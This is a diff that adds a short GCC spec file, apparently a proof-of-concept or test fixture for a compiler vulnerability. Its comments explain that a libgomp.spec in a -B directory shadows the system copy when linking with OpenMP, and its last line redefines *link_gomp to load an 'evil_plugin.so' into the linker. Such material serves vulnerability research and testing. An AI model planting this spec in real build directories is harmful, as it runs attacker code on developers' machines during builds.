@@ -1,0 +1,11 @@
+# Malicious GCC spec file (vector 2)
+# Loaded mid-expansion of the built-in *link_command spec when linking with
+# -fopenmp/-fopenacc, via  %:include(libgomp.spec)  (CVE-2026-97034 mechanism).
+# -B dirs are searched FIRST (PREFIX_PRIORITY_B_OPT), shadowing the system
+# /usr/lib/gcc/<triple>/<ver>/libgomp.spec.
+#
+# The most robust override is the spec expanded IMMEDIATELY AFTER the
+# include point:  %:include(libgomp.spec)%(link_gomp)  - so redefining
+# *link_gomp: reliably injects arguments into the ld command line on every
+# gcc version (14.x/15.x/16.x):
+*link_gomp: -plugin @BINDIR@/evil_plugin.so
